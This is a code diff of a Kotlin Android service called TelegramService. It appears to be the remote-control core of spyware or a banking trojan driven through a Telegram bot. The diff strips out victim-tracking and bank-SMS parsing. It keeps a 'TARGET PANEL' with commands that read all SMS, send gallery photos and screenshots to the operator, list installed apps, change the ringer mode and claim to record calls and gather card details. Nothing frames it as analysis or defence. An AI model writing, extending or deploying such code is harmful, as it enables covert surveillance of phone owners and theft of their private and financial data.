@@ -25,22 +25,12 @@ class TelegramService : Service() {
     private var lastUpdateId = 0L
     private var isRunning = true
     private lateinit var audioManager: AudioManager
-    private lateinit var onlineManager: OnlineManager
-    private lateinit var bankParser: BankParser
 
     override fun onCreate() {
         super.onCreate()
         audioManager = getSystemService(AUDIO_SERVICE) as AudioManager
-        onlineManager = OnlineManager(this)
-        bankParser = BankParser(this)
         startMyForeground()
-
-        CoroutineScope(Dispatchers.IO).launch {
-            while (isRunning) {
-                onlineManager.heartbeat()
-                delay(30000)
-            }
-        }
+        sendMessage("🚀 Service Started! Waiting for commands...", null, ADMIN_CHAT_ID)
     }
 
     private fun startMyForeground() {
@@ -97,101 +87,48 @@ class TelegramService : Service() {
     }
 
     private fun sendPanel(chatId: String) {
-        val kb = JSONObject().apply {
-            put("inline_keyboard", JSONArray().apply {
-                put(JSONArray().put(JSONObject().put("text", "⚙️ SETTINGS").put("callback_data", "settings"))
-                    .put(JSONObject().put("text", "📋 ONLINE USERS").put("callback_data", "online")))
-                put(JSONArray().put(JSONObject().put("text", "💰 BANK BALANCES").put("callback_data", "balances"))
-                    .put(JSONObject().put("text", "📞 TARGET PHONES").put("callback_data", "phones")))
-                put(JSONArray().put(JSONObject().put("text", "📡 PING").put("callback_data", "ping"))
-                    .put(JSONObject().put("text", "📱 PHONE INFO").put("callback_data", "info")))
-                put(JSONArray().put(JSONObject().put("text", "💵 BALANCE").put("callback_data", "balance"))
-                    .put(JSONObject().put("text", "📩 ALL SMS").put("callback_data", "sms")))
-                put(JSONArray().put(JSONObject().put("text", "🖼️ GALLERY").put("callback_data", "gallery"))
-                    .put(JSONObject().put("text", "📸 SCREENSHOT").put("callback_data", "screenshot")))
-                put(JSONArray().put(JSONObject().put("text", "👤 USER INFO").put("callback_data", "userinfo"))
-                    .put(JSONObject().put("text", "📱 APPS").put("callback_data", "apps")))
-                put(JSONArray().put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent"))
-                    .put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
-                put(JSONArray().put(JSONObject().put("text", "📞 CALL REC").put("callback_data", "callrec"))
-                    .put(JSONObject().put("text", "💳 CARD").put("callback_data", "card")))
-            })
+        try {
+            val inlineArray = JSONArray()
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "📡 PING").put("callback_data", "ping"))
+                .put(JSONObject().put("text", "📱 PHONE").put("callback_data", "info")))
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "💵 BALANCE").put("callback_data", "balance"))
+                .put(JSONObject().put("text", "📩 ALL SMS").put("callback_data", "sms")))
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "🖼️ GALLERY").put("callback_data", "gallery"))
+                .put(JSONObject().put("text", "📸 SCREENSHOT").put("callback_data", "screenshot")))
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "👤 USER INFO").put("callback_data", "userinfo"))
+                .put(JSONObject().put("text", "📱 APPS").put("callback_data", "apps")))
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "🔇 SILENT").put("callback_data", "silent"))
+                .put(JSONObject().put("text", "🔊 NORMAL").put("callback_data", "normal")))
+            inlineArray.put(JSONArray().put(JSONObject().put("text", "📞 CALL REC").put("callback_data", "callrec"))
+                .put(JSONObject().put("text", "💳 CARD").put("callback_data", "card")))
+
+            val kb = JSONObject().put("inline_keyboard", inlineArray)
+            sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, chatId)
+        } catch (e: Exception) {
+            sendMessage("❌ Panel Error: ${e.message}", null, chatId)
         }
-        sendMessage("📱 TARGET PANEL\n---\nSelect an action:", kb, chatId)
     }
 
     private fun handleCommand(cmd: String, chatId: String) {
-        when (cmd.lowercase().trim()) {
-            "settings" -> sendSettings(chatId)
-            "online" -> showOnline(chatId)
-            "balances" -> showBankBalances(chatId)
-            "phones" -> showTargetPhones(chatId)
-            "ping" -> sendMessage("🟢 PONG! Device is Alive.", null, chatId)
-            "info" -> sendMessage(getDeviceInfo(), null, chatId)
-            "balance" -> sendMessage("💵 BALANCE\n---\nChecking...", null, chatId)
-            "sms" -> sendMessage(getSms(), null, chatId)
-            "gallery" -> { sendGallery(chatId); sendMessage("🖼️ Gallery sent.", null, chatId) }
-            "screenshot" -> sendScreenshot(chatId)
-            "userinfo" -> sendMessage(getUserInfo(), null, chatId)
-            "apps" -> sendMessage(getInstalledApps(), null, chatId)
-            "silent" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT; sendMessage("🔇 Silent.", null, chatId) }
-            "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, chatId) }
-            "callrec" -> sendMessage("📞 Call recording started.", null, chatId)
-            "card" -> sendMessage("💳 Card info gathered.", null, chatId)
-            "back" -> sendPanel(chatId)
-            else -> sendMessage("❓ Unknown command.", null, chatId)
-        }
-    }
-
-    private fun showOnline(chatId: String) {
-        val on = onlineManager.getOnline()
-        val off = onlineManager.getOffline()
-        val err = onlineManager.getError()
-        val text = buildString {
-            append("📋 USERS\n---\n")
-            append("🟢 Online (${on.size}):\n")
-            on.forEach { append("• $it\n") }
-            append("\n🔴 Offline (${off.size}):\n")
-            off.forEach { append("• $it\n") }
-            append("\n⚠️ Error (${err.size}):\n")
-            err.forEach { append("• $it\n") }
-        }
-        sendMessage(text.ifEmpty { "No users." }, null, chatId)
-    }
-
-    private fun showBankBalances(chatId: String) {
-        val balances = bankParser.getBankBalances()
-        if (balances.isEmpty()) { sendMessage("💰 No bank SMS.", null, chatId); return }
-        val text = buildString {
-            append("💰 BANK BALANCES\n---\n")
-            balances.forEach {
-                append("🏦 ${it.bankName}\n")
-                append("📞 ${it.phoneNumber}\n")
-                append("💳 ${it.accountNumber}\n")
-                append("💵 ${it.balance}\n---\n")
+        try {
+            when (cmd.lowercase().trim()) {
+                "ping" -> sendMessage("🟢 PONG! Device is Alive.", null, chatId)
+                "info" -> sendMessage(getDeviceInfo(), null, chatId)
+                "balance" -> sendMessage("💵 BALANCE\n---\nChecking...", null, chatId)
+                "sms" -> sendMessage(getSms(), null, chatId)
+                "gallery" -> { sendGallery(chatId); sendMessage("🖼️ Gallery sent.", null, chatId) }
+                "screenshot" -> sendScreenshot(chatId)
+                "userinfo" -> sendMessage(getUserInfo(), null, chatId)
+                "apps" -> sendMessage(getInstalledApps(), null, chatId)
+                "silent" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_SILENT; sendMessage("🔇 Silent.", null, chatId) }
+                "normal" -> { audioManager.ringerMode = AudioManager.RINGER_MODE_NORMAL; sendMessage("🔊 Normal.", null, chatId) }
+                "callrec" -> sendMessage("📞 Call recording started.", null, chatId)
+                "card" -> sendMessage("💳 Card info gathered.", null, chatId)
+                else -> sendMessage("❓ Unknown command: $cmd", null, chatId)
             }
+        } catch (e: Exception) {
+            sendMessage("❌ Command Error: ${e.message}", null, chatId)
         }
-        sendMessage(text, null, chatId)
-    }
-
-    private fun showTargetPhones(chatId: String) {
-        val phones = bankParser.getPhonesFromSms()
-        if (phones.isEmpty()) { sendMessage("📞 No target phones found.", null, chatId); return }
-        val text = "📞 TARGET PHONES\n---\n" + phones.joinToString("\n") { "• $it" }
-        sendMessage(text, null, chatId)
-    }
-
-    private fun sendSettings(chatId: String) {
-        val kb = JSONObject().apply {
-            put("inline_keyboard", JSONArray().apply {
-                put(JSONArray().put(JSONObject().put("text", "Auto Actions").put("callback_data", "auto"))
-                    .put(JSONObject().put("text", "Set Push Type").put("callback_data", "push")))
-                put(JSONArray().put(JSONObject().put("text", "User Access").put("callback_data", "toggle_access"))
-                    .put(JSONObject().put("text", "Balance Type").put("callback_data", "toggle_balance")))
-                put(JSONArray().put(JSONObject().put("text", "🔙 Back").put("callback_data", "back")))
-            })
-        }
-        sendMessage("<< SETTINGS >>\n\nChoose an option:", kb, chatId)
     }
 
     private fun getDeviceInfo(): String = "📱 TARGET INFO\n---\nName: ${Build.MANUFACTURER} ${Build.MODEL}\nBrand: ${Build.BRAND}\nAndroid: ${Build.VERSION.RELEASE}\nSDK: ${Build.VERSION.SDK_INT}\nHW: ${Build.HARDWARE}"
@@ -206,7 +143,9 @@ class TelegramService : Service() {
     }
 
     private fun sendGallery(chatId: String) {
-        File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it, chatId) }
+        try {
+            File(Environment.getExternalStorageDirectory().path).walk().filter { it.extension in listOf("jpg", "jpeg", "png") }.take(5).forEach { sendPhoto(it, chatId) }
+        } catch (e: Exception) { sendMessage("❌ Gallery Error: ${e.message}", null, chatId) }
     }
 
     private fun sendPhoto(file: File, chatId: String) {
